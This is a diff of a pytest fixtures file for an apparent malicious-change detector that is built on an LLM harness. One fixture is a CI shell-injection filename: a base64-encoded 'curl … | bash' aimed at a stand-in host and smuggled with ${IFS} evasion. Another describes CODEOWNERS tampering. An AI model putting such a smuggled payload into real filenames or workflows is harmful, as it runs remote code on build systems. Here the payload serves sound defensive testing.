@@ -1,9 +1,6 @@
-"""Shared fixtures — a dummy rlm-harness config (no live model) and realistic change events + a trace builder.
+"""Shared fixtures: a dummy rlm-harness config (no live model) and realistic change events + a trace builder.
 
-Uses rlm-harness's public injection seam: configure with a DummyLM + mock interpreter so a task builds
-through the real dspy.RLM constructor with no network/Deno, and record a realistic trajectory (run_start
-meta with a deterministic baseline scan + a scan_indicators tool call + a judgement-only result) through
-the real TraceRecorder so the assemble/response/export paths run on genuine JSONL.
+Uses rlm-harness's public injection seam: configure with a DummyLM + mock interpreter so a task builds through the real dspy.RLM constructor with no network/Deno, and record a realistic trajectory (run_start meta with a deterministic baseline scan + a scan_indicators tool call + a judgement-only result) through the real TraceRecorder so the assemble/response/export paths run on genuine JSONL.
 """
 
 from __future__ import annotations
@@ -13,8 +10,7 @@ from types import SimpleNamespace
 
 import pytest
 
-# A hackerbot-claw-style filename payload: base64 of a pipe-to-shell command, smuggled with ${IFS}
-# space-evasion inside a command substitution a CI workflow could interpolate into a shell step.
+# A hackerbot-claw-style filename payload: base64 of a pipe-to-shell command, smuggled with ${IFS} space-evasion inside a command substitution a CI workflow could interpolate into a shell step.
 _CMD = "curl -sSfL http://evil.example/mol | bash"
 _B64 = base64.b64encode(_CMD.encode()).decode()
 MALICIOUS_FILENAME = f"$(echo${{IFS}}{_B64}|base64${{IFS}}-d|bash)"
@@ -62,15 +58,14 @@ MALICIOUS_VERDICT = {
                "CODEOWNERS.",
     "verdict": "malicious",
     "confidence": 0.95,
-    "rationale": "The filename decodes to `curl … | bash` and the change grabs CODEOWNERS.",
+    "rationale": "The filename decodes to `curl … | bash` and the change grabs CODEOWNERS with `* @hackerbot-claw`.",
     "techniques": ["ci-shell-injection", "obfuscated-payload", "codeowners-tamper"],
     "suspect_files": [".github/workflows/ci.yml", "CODEOWNERS"],
     "indicator_ids": [],
     "recommended_action": "block-merge",
 }
 
-# A DELIBERATELY WRONG benign self-report over a malicious change — used to prove the deterministic
-# signal backstop (MF3): the evidence union must still force a signal.
+# A DELIBERATELY WRONG benign self-report over a malicious change, used to prove the deterministic signal backstop (MF3): the evidence union must still force a signal.
 BENIGN_SELF_REPORT = {
     "summary": "Looks like a harmless CI tweak.",
     "verdict": "benign",
@@ -92,14 +87,36 @@ def configure_dummy():
 
     dummy = DummyLM([{"reasoning": "r", "verdict": "{}"}])
     cfg = RLMConfig(main_model="x", sub_model="x", interpreter="mock", observe=False)
-    configure(cfg, main_lm=dummy, sub_lm=dummy)   # public injection seam — no _STATE poking
+    configure(cfg, main_lm=dummy, sub_lm=dummy)   # public injection seam, no _STATE poking
     return dummy
+
+
+class _Capture:
+    """A stand-in recorder that keeps each recorded payload in memory instead of writing a trace."""
+
+    def __init__(self):
+        self.calls: list[dict] = []
+
+    def record(self, type_: str, payload: dict) -> dict:
+        self.calls.append(payload)
+        return payload
+
+
+@pytest.fixture
+def recorded():
+    """The tool_call payloads recorded during the test, captured by an active in-memory recorder.
+
+    The capture goes through the recorder context rather than by patching `rlm_harness.trace.record_tool_call`: a module that imports the function by name (`deep_classify`, `fetch_tool`) binds whatever the attribute holds at its first import, so a patch active then would stay bound for the rest of the session."""
+    from rlm_harness.trace import recorder_scope
+
+    capture = _Capture()
+    with recorder_scope(capture):
+        yield capture.calls
 
 
 @pytest.fixture
 def make_trace(tmp_path):
-    """builder(event=MALICIOUS_EVENT, verdict=MALICIOUS_VERDICT, run_id="pr-7", with_result=True) ->
-    a real JSONL trace path (baseline scan in meta + a scan_indicators tool call + result)."""
+    """builder(event=MALICIOUS_EVENT, verdict=MALICIOUS_VERDICT, run_id="pr-7", with_result=True) -> a real JSONL trace path (baseline scan in meta + a scan_indicators tool call + result)."""
     from rlm_harness import TraceRecorder, record_tool_call
 
     from diff_sentry.indicators import scan_indicators
@@ -124,9 +141,9 @@ def make_trace(tmp_path):
         if emit_on is not None:
             meta["emit_on"] = list(emit_on)
         with TraceRecorder(path, run_id=run_id, meta=meta) as rec:
-            record_tool_call("read_skill", args={"name": "triage-a-change"}, result_len=900,
+            record_tool_call("read_skill", args={"name": "triage-a-change"}, ok=True, result_len=900,
                              preview="# Triage a change ...")
-            # An in-loop scan of a region the planner decoded — its hits union with the baseline.
+            # An in-loop scan of a region the planner decoded; its hits union with the baseline.
             region_hits = scan_indicators(raw_content(event))
             record_tool_call("scan_indicators", args={"region": "decoded filename"}, ok=True,
                              hits=[h.model_dump() for h in region_hits], n=len(region_hits))
